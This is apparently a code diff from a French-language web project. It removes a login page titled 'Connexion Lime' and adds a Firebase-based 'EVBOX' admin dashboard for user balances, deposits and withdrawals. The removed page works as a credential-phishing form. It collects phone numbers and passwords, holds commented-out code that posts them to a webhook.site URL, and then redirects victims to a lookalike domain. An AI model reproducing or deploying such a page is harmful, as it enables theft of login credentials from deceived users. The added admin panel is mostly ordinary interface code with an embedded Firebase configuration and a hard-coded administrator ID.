@@ -1,129 +1,668 @@
 <!DOCTYPE html>
-<html lang="fr">
+<html lang="fr" data-theme="light">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-  <title>Connexion Lime</title>
-  <style>
-    body {
-      margin: 0;
-      font-family: sans-serif;
-      background-color: #f7f7f7;
-      color: #333;
-    }
-    .header-img {
-      width: 100%;
-      height: 35vh;
-      object-fit: cover;
-    }
-    .login-container {
-      background-color: white;
-      max-width: 400px;
-      margin: -50px auto 0;
-      padding: 30px 20px;
-      border-radius: 10px;
-      box-shadow: 0 0 20px rgba(0,0,0,0.2);
-    }
-    h2 {
-      text-align: center;
-      color: #0284c7;
-    }
-    .phone-group {
-      display: flex;
-      margin-bottom: 15px;
-    }
-    .phone-group select {
-      width: 30%;
-      padding: 10px;
-      border: 1px solid #ccc;
-      border-radius: 4px 0 0 4px;
-    }
-    .phone-group input {
-      width: 70%;
-      padding: 10px;
-      border: 1px solid #ccc;
-      border-left: none;
-      border-radius: 0 4px 4px 0;
-    }
-    input[type="password"], button {
-      width: 100%;
-      padding: 12px;
-      margin-top: 10px;
-      border-radius: 5px;
-      border: 1px solid #ccc;
-    }
-    button {
-      background-color: #0284c7;
-      color: white;
-      border: none;
-      cursor: pointer;
-      transition: background 0.3s;
-    }
-    button:hover {
-      background-color: #026ca0;
-    }
-    .error {
-      color: red;
-      text-align: center;
-      margin-top: 10px;
-    }
-  </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Super Admin - EVBOX</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+:root{
+  --primary:#2EA88A; --primary-d:#1a7a61; --primary-soft:#e3f5ef;
+  --bg:#f2f5f4; --card:#ffffff; --text:#17302a; --muted:#6b7f78; --line:#e4ebe8;
+  --danger:#e11d48; --danger-soft:#fde8ed; --warning:#d97706; --warning-soft:#fef3dc;
+  --success:#0f9f6e; --success-soft:#dcf5ea; --side:#10382e; --side-text:#b9d3ca;
+  --shadow:0 1px 2px rgba(16,56,46,.06),0 6px 20px rgba(16,56,46,.05);
+  --r:14px;
+}
+:root[data-theme="dark"]{
+  --bg:#0d1a16; --card:#14251f; --text:#e6f1ed; --muted:#8aa39a; --line:#223730;
+  --primary-soft:#173a30; --danger-soft:#3a1822; --warning-soft:#3a2d12; --success-soft:#133a2b;
+  --side:#0a1411; --side-text:#8fb0a4; --shadow:0 1px 2px rgba(0,0,0,.4);
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html,body{height:100%}
+body{font-family:'Plus Jakarta Sans','Segoe UI',system-ui,sans-serif;background:var(--bg);color:var(--text);font-size:14px;line-height:1.5;-webkit-font-smoothing:antialiased}
+button,input,select{font:inherit;color:inherit}
+:focus-visible{outline:2px solid var(--primary);outline-offset:2px}
+[hidden]{display:none!important}
+
+/* Gate */
+#gate{height:100%;display:grid;place-items:center;text-align:center;padding:24px}
+#gate .box{max-width:360px}
+#gate h1{font-size:22px;margin-bottom:6px}
+#gate p{color:var(--muted)}
+.spinner{width:28px;height:28px;border:3px solid var(--line);border-top-color:var(--primary);border-radius:50%;animation:spin .8s linear infinite;margin:0 auto 14px}
+@keyframes spin{to{transform:rotate(360deg)}}
+
+/* Layout */
+#app{display:flex;height:100%}
+.sidebar{width:250px;background:var(--side);color:var(--side-text);display:flex;flex-direction:column;flex-shrink:0;transition:transform .25s}
+.brand{display:flex;align-items:center;gap:10px;padding:22px 20px;color:#fff;font-weight:800;font-size:18px;letter-spacing:.2px}
+.brand i{width:34px;height:34px;border-radius:10px;background:var(--primary);display:grid;place-items:center;font-style:normal;font-size:16px}
+.menu{flex:1;padding:8px 12px;display:flex;flex-direction:column;gap:4px}
+.menu button{display:flex;align-items:center;gap:12px;width:100%;padding:11px 12px;background:none;border:none;border-radius:10px;color:inherit;cursor:pointer;text-align:left;font-weight:500;transition:background .15s,color .15s}
+.menu button:hover{background:rgba(255,255,255,.07);color:#fff}
+.menu button.active{background:var(--primary);color:#fff}
+.menu .ico{width:20px;text-align:center}
+.menu .badge{margin-left:auto;background:var(--warning);color:#fff;font-size:11px;font-weight:700;padding:1px 8px;border-radius:99px}
+.menu button.active .badge{background:#fff;color:var(--primary-d)}
+.side-foot{padding:14px 12px 18px}
+.side-foot button{width:100%;padding:11px;border-radius:10px;border:1px solid rgba(255,255,255,.12);background:none;color:#fff;cursor:pointer;font-weight:600}
+.side-foot button:hover{background:rgba(255,255,255,.08)}
+
+.main{flex:1;min-width:0;display:flex;flex-direction:column;overflow-y:auto}
+.topbar{position:sticky;top:0;z-index:5;background:color-mix(in srgb,var(--card) 92%,transparent);backdrop-filter:blur(8px);border-bottom:1px solid var(--line);padding:14px 24px;display:flex;align-items:center;gap:12px}
+.topbar h2{font-size:19px;font-weight:700;flex:1}
+.hamb{display:none}
+.chip{display:inline-flex;align-items:center;gap:8px;padding:6px 12px;border-radius:99px;background:var(--primary-soft);color:var(--primary-d);font-weight:600;font-size:12px}
+:root[data-theme="dark"] .chip{color:var(--primary)}
+.content{padding:24px;max-width:1280px;width:100%;margin:0 auto}
+
+/* Controls */
+.icon-btn{width:38px;height:38px;border-radius:10px;border:1px solid var(--line);background:var(--card);cursor:pointer;display:grid;place-items:center;font-size:16px}
+.icon-btn:hover{border-color:var(--primary)}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:6px;padding:9px 14px;border:1px solid transparent;border-radius:10px;cursor:pointer;font-weight:600;font-size:13px;transition:filter .15s,transform .05s}
+.btn:hover{filter:brightness(.95)} .btn:active{transform:translateY(1px)}
+.btn-primary{background:var(--primary);color:#fff}
+.btn-ghost{background:var(--card);border-color:var(--line);color:var(--text)}
+.btn-danger{background:var(--danger);color:#fff}
+.btn-ok{background:var(--success);color:#fff}
+.btn-sm{padding:5px 10px;font-size:12px;border-radius:8px}
+.btn[disabled]{opacity:.5;cursor:not-allowed}
+.input,select.input{padding:10px 12px;border:1px solid var(--line);border-radius:10px;background:var(--card);outline:none;min-width:0}
+.input:focus{border-color:var(--primary);box-shadow:0 0 0 3px var(--primary-soft)}
+.toolbar{display:flex;flex-wrap:wrap;gap:10px;margin-bottom:16px;align-items:center}
+.toolbar .grow{flex:1;min-width:220px}
+
+/* Cards */
+.grid-stats{display:grid;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));gap:16px;margin-bottom:20px}
+.stat{background:var(--card);border-radius:var(--r);padding:18px;box-shadow:var(--shadow);border:1px solid var(--line)}
+.stat .l{color:var(--muted);font-size:13px;font-weight:500}
+.stat .v{font-size:26px;font-weight:800;margin-top:4px;letter-spacing:-.5px}
+.stat .s{color:var(--muted);font-size:12px;margin-top:2px}
+.stat.hl{background:var(--primary);color:#fff;border-color:var(--primary)}
+.stat.hl .l,.stat.hl .s{color:rgba(255,255,255,.8)}
+.cols{display:grid;grid-template-columns:2fr 1fr;gap:16px;margin-bottom:16px}
+.card{background:var(--card);border-radius:var(--r);box-shadow:var(--shadow);border:1px solid var(--line);padding:18px}
+.card h3{font-size:15px;font-weight:700;margin-bottom:14px;display:flex;justify-content:space-between;align-items:center}
+.legend{display:flex;gap:14px;font-size:12px;font-weight:500;color:var(--muted)}
+.legend span::before{content:"";display:inline-block;width:10px;height:10px;border-radius:3px;margin-right:6px;background:var(--c)}
+.chart{display:flex;align-items:flex-end;gap:10px;height:190px;padding-top:10px}
+.chart .day{flex:1;display:flex;flex-direction:column;align-items:center;gap:6px;height:100%}
+.chart .bars{flex:1;display:flex;align-items:flex-end;gap:4px;width:100%;justify-content:center}
+.chart .bar{width:40%;max-width:26px;border-radius:6px 6px 0 0;min-height:2px;background:var(--c)}
+.chart .lbl{font-size:11px;color:var(--muted)}
+.list{display:flex;flex-direction:column}
+.row{display:flex;align-items:center;gap:12px;padding:10px 0;border-bottom:1px solid var(--line)}
+.row:last-child{border-bottom:none}
+.row .grow{flex:1;min-width:0}
+.row .t{font-weight:600;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.row .m{color:var(--muted);font-size:12px}
+.avatar{width:36px;height:36px;border-radius:50%;background:var(--primary-soft);color:var(--primary-d);display:grid;place-items:center;font-weight:700;font-size:13px;flex-shrink:0}
+:root[data-theme="dark"] .avatar{color:var(--primary)}
+
+/* Tables */
+.table-wrap{background:var(--card);border-radius:var(--r);box-shadow:var(--shadow);border:1px solid var(--line);overflow-x:auto}
+table{width:100%;border-collapse:collapse;min-width:680px}
+th,td{padding:12px 16px;text-align:left;border-bottom:1px solid var(--line);white-space:nowrap}
+th{background:color-mix(in srgb,var(--bg) 60%,var(--card));color:var(--muted);font-weight:600;font-size:12px;user-select:none}
+th.sortable{cursor:pointer} th.sortable:hover{color:var(--text)}
+tbody tr:hover{background:color-mix(in srgb,var(--primary-soft) 45%,transparent)}
+tbody tr:last-child td{border-bottom:none}
+td.num{font-variant-numeric:tabular-nums;font-weight:700}
+.uid{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:11px;color:var(--muted);cursor:pointer;background:none;border:none;padding:2px 4px;border-radius:4px}
+.uid:hover{background:var(--primary-soft);color:var(--primary-d)}
+.actions{display:flex;gap:6px;justify-content:flex-end}
+.pill{display:inline-block;padding:2px 10px;border-radius:99px;font-size:12px;font-weight:600}
+.pill.pending{background:var(--warning-soft);color:var(--warning)}
+.pill.ok{background:var(--success-soft);color:var(--success)}
+.pill.ko{background:var(--danger-soft);color:var(--danger)}
+.empty{padding:44px 20px;text-align:center;color:var(--muted)}
+.empty b{display:block;color:var(--text);margin-bottom:4px;font-size:15px}
+.pager{display:flex;justify-content:space-between;align-items:center;padding:12px 4px;color:var(--muted);font-size:13px;flex-wrap:wrap;gap:8px}
+.pager div{display:flex;gap:8px;align-items:center}
+.skel td{padding:16px}
+.skel span{display:block;height:12px;border-radius:6px;background:linear-gradient(90deg,var(--line),var(--bg),var(--line));background-size:200% 100%;animation:sh 1.2s infinite}
+@keyframes sh{to{background-position:-200% 0}}
+
+/* Modal */
+.overlay{position:fixed;inset:0;background:rgba(5,20,15,.55);display:grid;place-items:center;padding:16px;z-index:50;animation:fade .15s}
+.modal{background:var(--card);border-radius:18px;width:100%;max-width:460px;max-height:92vh;overflow:auto;padding:22px;box-shadow:0 20px 60px rgba(0,0,0,.3);animation:pop .18s}
+.modal h3{font-size:17px;margin-bottom:4px}
+.modal .sub{color:var(--muted);margin-bottom:16px;font-size:13px}
+.field{margin-bottom:12px}
+.field label{display:block;font-size:12px;font-weight:600;color:var(--muted);margin-bottom:4px}
+.field .input{width:100%}
+.check{display:flex;gap:10px;align-items:flex-start;padding:10px 12px;background:var(--bg);border-radius:10px;margin:8px 0;font-size:13px;cursor:pointer}
+.check input{margin-top:3px;accent-color:var(--primary)}
+.modal-foot{display:flex;justify-content:flex-end;gap:8px;margin-top:18px}
+.adjust{display:flex;gap:8px;align-items:center}
+.adjust .input{flex:1}
+.kv{display:grid;grid-template-columns:auto 1fr;gap:4px 14px;font-size:12px;background:var(--bg);padding:10px 12px;border-radius:10px;margin-top:6px;max-height:140px;overflow:auto}
+.kv dt{color:var(--muted)} .kv dd{word-break:break-all}
+@keyframes fade{from{opacity:0}} @keyframes pop{from{opacity:0;transform:scale(.97) translateY(6px)}}
+
+/* Toasts */
+#toasts{position:fixed;right:18px;bottom:18px;display:flex;flex-direction:column;gap:8px;z-index:80}
+.toast{background:var(--text);color:var(--bg);padding:11px 16px;border-radius:12px;font-weight:600;box-shadow:0 8px 24px rgba(0,0,0,.25);animation:pop .2s;max-width:340px}
+.toast.ok{background:var(--success);color:#fff} .toast.err{background:var(--danger);color:#fff}
+
+/* Responsive */
+@media(max-width:900px){
+  .cols{grid-template-columns:1fr}
+  .sidebar{position:fixed;inset:0 auto 0 0;z-index:40;transform:translateX(-100%)}
+  .sidebar.open{transform:none}
+  .hamb{display:grid}
+  .content{padding:16px} .topbar{padding:12px 16px}
+  .chip{display:none}
+}
+@media(prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
+</style>
 </head>
 <body>
-  <img src="https://postimg.cc/pmmz2PqM" alt="Lime" class="header-img"/>
-  <div class="login-container">
-    <h2>Connexion</h2>
-    <form id="loginForm">
-      <div class="phone-group">
-        <select id="country-code">
-          <option value="+226">+226</option>
-          <option value="+225">+225</option>
-          <option value="+33">+33</option>
-          <option value="+1">+1</option>
-        </select>
-        <input type="tel" id="phone" placeholder="Numéro de téléphone" required/>
-      </div>
-      <input type="password" id="password" placeholder="Mot de passe" required/>
-      <div class="error" id="error"></div>
-      <button type="submit">Se connecter</button>
-    </form>
+
+<div id="gate"><div class="box"><div class="spinner"></div><p>Vérification de l'accès…</p></div></div>
+
+<div id="app" hidden>
+  <aside class="sidebar" id="sidebar">
+    <div class="brand"><i>⚡</i> EVBOX Admin</div>
+    <nav class="menu">
+      <button data-tab="dashboard" class="active"><span class="ico">📊</span> Tableau de bord</button>
+      <button data-tab="users"><span class="ico">👥</span> Utilisateurs</button>
+      <button data-tab="depots"><span class="ico">💰</span> Dépôts <span class="badge" id="badge-depots" hidden>0</span></button>
+      <button data-tab="retraits"><span class="ico">💸</span> Retraits <span class="badge" id="badge-retraits" hidden>0</span></button>
+    </nav>
+    <div class="side-foot"><button id="btn-logout">Déconnexion</button></div>
+  </aside>
+
+  <div class="main">
+    <header class="topbar">
+      <button class="icon-btn hamb" id="btn-hamb" aria-label="Menu">☰</button>
+      <h2 id="pageTitle">Tableau de bord</h2>
+      <span class="chip" id="adminChip">Admin</span>
+      <button class="icon-btn" id="btn-refresh" title="Actualiser les données" aria-label="Actualiser">⟳</button>
+      <button class="icon-btn" id="btn-theme" title="Changer de thème" aria-label="Thème">🌙</button>
+    </header>
+
+    <main class="content">
+
+      <!-- DASHBOARD -->
+      <section id="tab-dashboard">
+        <div class="grid-stats" id="stats"></div>
+        <div class="cols">
+          <div class="card">
+            <h3>Activité des 7 derniers jours
+              <span class="legend"><span style="--c:var(--primary)">Dépôts</span><span style="--c:var(--warning)">Retraits</span></span>
+            </h3>
+            <div class="chart" id="chart"></div>
+          </div>
+          <div class="card">
+            <h3>Plus gros soldes</h3>
+            <div class="list" id="top-users"></div>
+          </div>
+        </div>
+        <div class="card">
+          <h3>À traiter en priorité</h3>
+          <div class="list" id="pending-list"></div>
+        </div>
+      </section>
+
+      <!-- USERS -->
+      <section id="tab-users" hidden>
+        <div class="toolbar">
+          <input class="input grow" id="searchUser" type="search" placeholder="Rechercher par téléphone, UID ou code…">
+          <select class="input" id="filterBal">
+            <option value="all">Tous les soldes</option>
+            <option value="pos">Solde supérieur à 0</option>
+            <option value="zero">Solde à 0</option>
+          </select>
+          <button class="btn btn-ghost" id="exportUsers">Exporter CSV</button>
+        </div>
+        <div class="table-wrap">
+          <table>
+            <thead><tr>
+              <th class="sortable" data-sort="phone">Téléphone</th>
+              <th>UID</th>
+              <th class="sortable" data-sort="solde">Solde</th>
+              <th class="sortable" data-sort="myCode">Code</th>
+              <th></th>
+            </tr></thead>
+            <tbody id="tbody-users"></tbody>
+          </table>
+        </div>
+        <div class="pager" id="pager-users"></div>
+      </section>
+
+      <!-- DEPOTS -->
+      <section id="tab-depots" hidden>
+        <div class="toolbar">
+          <input class="input grow" id="search-depots" type="search" placeholder="Rechercher par téléphone, UID ou montant…">
+          <select class="input" id="status-depots">
+            <option value="all">Tous les statuts</option><option value="pending">En attente</option>
+            <option value="ok">Validés</option><option value="ko">Rejetés</option>
+          </select>
+          <button class="btn btn-ghost" id="export-depots">Exporter CSV</button>
+        </div>
+        <div class="table-wrap"><table>
+          <thead><tr><th>Date</th><th>Utilisateur</th><th>Montant</th><th>Statut</th><th></th></tr></thead>
+          <tbody id="tbody-depots"></tbody>
+        </table></div>
+        <div class="pager" id="total-depots"></div>
+      </section>
+
+      <!-- RETRAITS -->
+      <section id="tab-retraits" hidden>
+        <div class="toolbar">
+          <input class="input grow" id="search-retraits" type="search" placeholder="Rechercher par téléphone, UID ou montant…">
+          <select class="input" id="status-retraits">
+            <option value="all">Tous les statuts</option><option value="pending">En attente</option>
+            <option value="ok">Validés</option><option value="ko">Rejetés</option>
+          </select>
+          <button class="btn btn-ghost" id="export-retraits">Exporter CSV</button>
+        </div>
+        <div class="table-wrap"><table>
+          <thead><tr><th>Date</th><th>Utilisateur</th><th>Montant</th><th>Statut</th><th></th></tr></thead>
+          <tbody id="tbody-retraits"></tbody>
+        </table></div>
+        <div class="pager" id="total-retraits"></div>
+      </section>
+
+    </main>
   </div>
+</div>
 
-  <script>
-    const form = document.getElementById('loginForm');
-    form.addEventListener('submit', function(e) {
-      e.preventDefault();
-      const code = document.getElementById('country-code').value;
-      const phone = document.getElementById('phone').value.trim();
-      const password = document.getElementById('password').value.trim();
+<div id="toasts" aria-live="polite"></div>
 
-      if (!phone || !password) {
-        document.getElementById('error').innerText = "Veuillez remplir tous les champs.";
-        return;
-      }
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+import { getAuth, onAuthStateChanged, signOut } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-auth.js";
+import { getFirestore, collection, getDocs, doc, updateDoc, deleteDoc, runTransaction, increment, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore.js";
 
-      document.getElementById('error').innerText = "";
+const firebaseConfig = { apiKey: "AIzaSyADhWGR73RQwOYDbaCkqrXh5nd6wn9_8Tc", projectId: "evbox-35d7e", authDomain: "evbox-35d7e.firebaseapp.com", appId: "1:875584863799:web:3458424e776c7e71f549b2" };
+const app = initializeApp(firebaseConfig);
+const auth = getAuth(app);
+const db = getFirestore(app);
 
-      const data = { phone: code + phone, password };
-      console.log("Données soumises :", data);
+/* 🚨 METTEZ VOTRE UID ICI */
+const ADMIN_UID = "SOYN79S85Gb4n1kTn0e6pSojZrW2"; 
+/* Noms des collections Firestore pour les dépôts et retraits */
+const COL_DEPOTS = 'depots';
+const COL_RETRAITS = 'retraits';
 
-      // Envoyer les données à ton webhook (décommente si besoin) :
-      /*
-      fetch("https://webhook.site/b1fb39f5-27fc-412a-adba-4a0bdd868cb5", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(data)
-      })
-      .then(response => {
-        window.location.href = "https://onea-limeee.com/?from=My";
-      })
-      .catch(error => console.error(error));
-      */
+const $ = (s, r = document) => r.querySelector(s);
+const $$ = (s, r = document) => [...r.querySelectorAll(s)];
+const esc = v => String(v ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const nf = new Intl.NumberFormat('fr-FR');
+const money = n => nf.format(Math.round(Number(n) || 0)) + ' F';
 
-      // Pour test, sans envoi :
-      alert("Connexion réussie !");
-      window.location.href = "https://onea-limeee.com/?from=My";
+const state = {
+  users: [], depots: [], retraits: [],
+  tab: 'dashboard',
+  sort: { key: 'solde', dir: 'desc' },
+  page: 1, perPage: 15,
+  q: { users: '', depots: '', retraits: '' },
+  status: { depots: 'all', retraits: 'all' },
+  balFilter: 'all'
+};
+
+/* ---------- Helpers données ---------- */
+const getUid = x => x.uid || x.userId || x.userUid || x.user || '';
+const getAmt = x => Number(x.montant ?? x.amount ?? x.somme ?? 0) || 0;
+const statusField = x => ('status' in x && !('statut' in x)) ? 'status' : 'statut';
+const getStatus = x => {
+  const s = String(x.statut ?? x.status ?? 'en attente').toLowerCase();
+  if (/attente|pending|wait/.test(s)) return 'pending';
+  if (/rej|refus|declin|annul|fail|échou|echou/.test(s)) return 'ko';
+  if (/valid|approuv|approv|success|confirm|pay|termin|compl/.test(s)) return 'ok';
+  return 'pending';
+};
+const statusLabel = { pending: 'En attente', ok: 'Validé', ko: 'Rejeté' };
+const toDate = x => {
+  const v = x.createdAt ?? x.date ?? x.timestamp ?? x.created;
+  if (!v) return null;
+  const d = v.toDate ? v.toDate() : new Date(v.seconds ? v.seconds * 1000 : v);
+  return isNaN(d) ? null : d;
+};
+const fmtDate = d => d ? d.toLocaleString('fr-FR', { dateStyle: 'short', timeStyle: 'short' }) : '—';
+const userById = id => state.users.find(u => u.id === id);
+const userLabel = id => { const u = userById(id); return u?.phone || (id ? id.slice(0, 10) + '…' : 'Inconnu'); };
+const initials = s => String(s || '?').replace(/\D/g, '').slice(-2) || String(s || '?').slice(0, 2).toUpperCase();
+
+/* ---------- UI utilitaires ---------- */
+function toast(msg, type = '') {
+  const t = document.createElement('div');
+  t.className = 'toast ' + type; t.textContent = msg;
+  $('#toasts').appendChild(t);
+  setTimeout(() => t.remove(), 3600);
+}
+function openModal(html) {
+  closeModal();
+  const o = document.createElement('div');
+  o.className = 'overlay'; o.id = 'overlay';
+  o.innerHTML = `<div class="modal" role="dialog" aria-modal="true">${html}</div>`;
+  o.addEventListener('mousedown', e => { if (e.target === o) closeModal(); });
+  document.body.appendChild(o);
+  const first = $('input,select,button.btn-primary,button.btn-danger,button.btn-ok', o);
+  if (first) first.focus();
+  return o;
+}
+function closeModal() { $('#overlay')?.remove(); }
+document.addEventListener('keydown', e => { if (e.key === 'Escape') { closeModal(); $('#sidebar').classList.remove('open'); } });
+
+function confirmDialog({ title, body, okLabel = 'Confirmer', cls = 'btn-primary', checks = [] }) {
+  return new Promise(resolve => {
+    const o = openModal(`
+      <h3>${esc(title)}</h3>
+      <div class="sub">${body}</div>
+      ${checks.map((c, i) => `<label class="check"><input type="checkbox" data-i="${i}" ${c.checked ? 'checked' : ''}><span>${esc(c.label)}</span></label>`).join('')}
+      <div class="modal-foot">
+        <button class="btn btn-ghost" data-no>Annuler</button>
+        <button class="btn ${cls}" data-yes>${esc(okLabel)}</button>
+      </div>`);
+    $('[data-no]', o).onclick = () => { closeModal(); resolve(null); };
+    $('[data-yes]', o).onclick = () => {
+      const vals = $$('input[data-i]', o).map(i => i.checked);
+      closeModal(); resolve({ checks: vals });
+    };
+  });
+}
+function downloadCSV(rows, name) {
+  if (!rows.length) { toast('Aucune donnée à exporter', 'err'); return; }
+  const keys = Object.keys(rows[0]);
+  const csv = [keys.join(';'), ...rows.map(r => keys.map(k => '"' + String(r[k] ?? '').replace(/"/g, '""') + '"').join(';'))].join('\n');
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(new Blob(['\ufeff' + csv], { type: 'text/csv;charset=utf-8' }));
+  a.download = name + '-' + new Date().toISOString().slice(0, 10) + '.csv';
+  a.click(); URL.revokeObjectURL(a.href);
+  toast('Export téléchargé', 'ok');
+}
+async function copy(text) {
+  try { await navigator.clipboard.writeText(text); toast('UID copié', 'ok'); } catch { toast('Copie impossible', 'err'); }
+}
+const skeleton = (cols, n = 5) => Array.from({ length: n }, () => `<tr class="skel">${'<td><span></span></td>'.repeat(cols)}</tr>`).join('');
+
+/* ---------- Auth ---------- */
+onAuthStateChanged(auth, user => {
+  if (!user || user.uid !== ADMIN_UID) {
+    $('#gate').innerHTML = `<div class="box"><h1 style="color:var(--danger)">Accès refusé</h1><p>Ce panneau est réservé à l'administrateur.</p><p style="margin-top:16px"><a href="connexion.html" class="btn btn-primary" style="text-decoration:none">Se connecter</a></p></div>`;
+    return;
+  }
+  $('#gate').hidden = true; $('#app').hidden = false;
+  $('#adminChip').textContent = 'Admin · ' + user.uid.slice(0, 6);
+  loadAll();
+});
+
+/* ---------- Chargement ---------- */
+async function fetchCol(name) {
+  try {
+    const s = await getDocs(collection(db, name));
+    return s.docs.map(d => ({ id: d.id, ...d.data() }));
+  } catch (e) { toast(`Collection « ${name} » : ${e.message}`, 'err'); return []; }
+}
+async function loadAll() {
+  $('#tbody-users').innerHTML = skeleton(5);
+  const [u, d, r] = await Promise.all([fetchCol('users'), fetchCol(COL_DEPOTS), fetchCol(COL_RETRAITS)]);
+  state.users = u; state.depots = d; state.retraits = r;
+  renderAll();
+}
+const byDateDesc = (a, b) => (toDate(b)?.getTime() || 0) - (toDate(a)?.getTime() || 0);
+function renderAll() { renderBadges(); renderDashboard(); renderUsers(); renderTx('depots'); renderTx('retraits'); }
+
+/* ---------- Navigation ---------- */
+const titles = { dashboard: 'Tableau de bord', users: 'Gestion des utilisateurs', depots: 'Dépôts', retraits: 'Retraits' };
+function showTab(t) {
+  state.tab = t;
+  ['dashboard', 'users', 'depots', 'retraits'].forEach(k => $('#tab-' + k).hidden = k !== t);
+  $$('.menu button').forEach(b => b.classList.toggle('active', b.dataset.tab === t));
+  $('#pageTitle').textContent = titles[t];
+  $('#sidebar').classList.remove('open');
+  history.replaceState(null, '', '#' + t);
+}
+$$('.menu button').forEach(b => b.onclick = () => showTab(b.dataset.tab));
+$('#btn-hamb').onclick = () => $('#sidebar').classList.toggle('open');
+$('#btn-logout').onclick = async () => { await signOut(auth); location.href = 'connexion.html'; };
+$('#btn-refresh').onclick = async () => { toast('Actualisation…'); await loadAll(); toast('Données à jour', 'ok'); };
+
+/* Thème */
+function setTheme(t) {
+  document.documentElement.dataset.theme = t;
+  $('#btn-theme').textContent = t === 'dark' ? '☀️' : '🌙';
+  try { localStorage.setItem('evbox-theme', t); } catch {}
+}
+let saved = 'light'; try { saved = localStorage.getItem('evbox-theme') || (matchMedia('(prefers-color-scheme:dark)').matches ? 'dark' : 'light'); } catch {}
+setTheme(saved);
+$('#btn-theme').onclick = () => setTheme(document.documentElement.dataset.theme === 'dark' ? 'light' : 'dark');
+
+/* ---------- Badges ---------- */
+function renderBadges() {
+  [['depots', state.depots], ['retraits', state.retraits]].forEach(([k, arr]) => {
+    const n = arr.filter(x => getStatus(x) === 'pending').length;
+    const b = $('#badge-' + k); b.hidden = !n; b.textContent = n;
+  });
+}
+
+/* ---------- Dashboard ---------- */
+function renderDashboard() {
+  const totalSolde = state.users.reduce((s, u) => s + (Number(u.solde) || 0), 0);
+  const pd = state.depots.filter(x => getStatus(x) === 'pending');
+  const pr = state.retraits.filter(x => getStatus(x) === 'pending');
+  const sum = a => a.reduce((s, x) => s + getAmt(x), 0);
+  const okD = sum(state.depots.filter(x => getStatus(x) === 'ok'));
+  const okR = sum(state.retraits.filter(x => getStatus(x) === 'ok'));
+  $('#stats').innerHTML = `
+    <div class="stat hl"><div class="l">Solde total des utilisateurs</div><div class="v">${money(totalSolde)}</div><div class="s">${nf.format(state.users.length)} comptes</div></div>
+    <div class="stat"><div class="l">Dépôts en attente</div><div class="v">${pd.length}</div><div class="s">${money(sum(pd))} à valider</div></div>
+    <div class="stat"><div class="l">Retraits en attente</div><div class="v">${pr.length}</div><div class="s">${money(sum(pr))} à payer</div></div>
+    <div class="stat"><div class="l">Total validé</div><div class="v">${money(okD)}</div><div class="s">dépôts · ${money(okR)} retirés</div></div>`;
+
+  // Graphique 7 jours
+  const days = Array.from({ length: 7 }, (_, i) => { const d = new Date(); d.setHours(0, 0, 0, 0); d.setDate(d.getDate() - (6 - i)); return d; });
+  const bucket = arr => days.map(d => arr.filter(x => { const t = toDate(x); return t && t.toDateString() === d.toDateString() && getStatus(x) !== 'ko'; }).reduce((s, x) => s + getAmt(x), 0));
+  const dd = bucket(state.depots), rr = bucket(state.retraits);
+  const max = Math.max(1, ...dd, ...rr);
+  $('#chart').innerHTML = days.map((d, i) => `
+    <div class="day" title="${esc(d.toLocaleDateString('fr-FR'))} : ${money(dd[i])} déposés, ${money(rr[i])} retirés">
+      <div class="bars">
+        <div class="bar" style="--c:var(--primary);height:${dd[i] / max * 100}%"></div>
+        <div class="bar" style="--c:var(--warning);height:${rr[i] / max * 100}%"></div>
+      </div>
+      <div class="lbl">${d.toLocaleDateString('fr-FR', { weekday: 'short' })}</div>
+    </div>`).join('');
+
+  // Top soldes
+  const top = [...state.users].sort((a, b) => (Number(b.solde) || 0) - (Number(a.solde) || 0)).slice(0, 5);
+  $('#top-users').innerHTML = top.length ? top.map(u => `
+    <div class="row"><div class="avatar">${esc(initials(u.phone))}</div>
+      <div class="grow"><div class="t">${esc(u.phone || 'N/A')}</div><div class="m">Code ${esc(u.myCode || '—')}</div></div>
+      <b>${money(u.solde)}</b></div>`).join('') : `<div class="empty">Aucun utilisateur</div>`;
+
+  // À traiter
+  const todo = [
+    ...pd.map(x => ({ ...x, _k: 'depots' })), ...pr.map(x => ({ ...x, _k: 'retraits' }))
+  ].sort(byDateDesc).slice(0, 6);
+  $('#pending-list').innerHTML = todo.length ? todo.map(x => `
+    <div class="row"><div class="avatar">${x._k === 'depots' ? '💰' : '💸'}</div>
+      <div class="grow"><div class="t">${x._k === 'depots' ? 'Dépôt' : 'Retrait'} de ${money(getAmt(x))}</div><div class="m">${esc(userLabel(getUid(x)))} · ${fmtDate(toDate(x))}</div></div>
+      <button class="btn btn-ghost btn-sm" data-goto="${x._k}">Traiter</button></div>`).join('')
+    : `<div class="empty"><b>Tout est à jour</b>Aucune demande en attente.</div>`;
+  $$('[data-goto]').forEach(b => b.onclick = () => showTab(b.dataset.goto));
+}
+
+/* ---------- Utilisateurs ---------- */
+function filteredUsers() {
+  const q = state.q.users.toLowerCase();
+  let a = state.users.filter(u => {
+    if (state.balFilter === 'pos' && !(Number(u.solde) > 0)) return false;
+    if (state.balFilter === 'zero' && Number(u.solde) > 0) return false;
+    return !q || [u.phone, u.id, u.myCode].some(v => String(v ?? '').toLowerCase().includes(q));
+  });
+  const { key, dir } = state.sort;
+  a.sort((x, y) => {
+    const vx = key === 'solde' ? Number(x[key]) || 0 : String(x[key] ?? '').toLowerCase();
+    const vy = key === 'solde' ? Number(y[key]) || 0 : String(y[key] ?? '').toLowerCase();
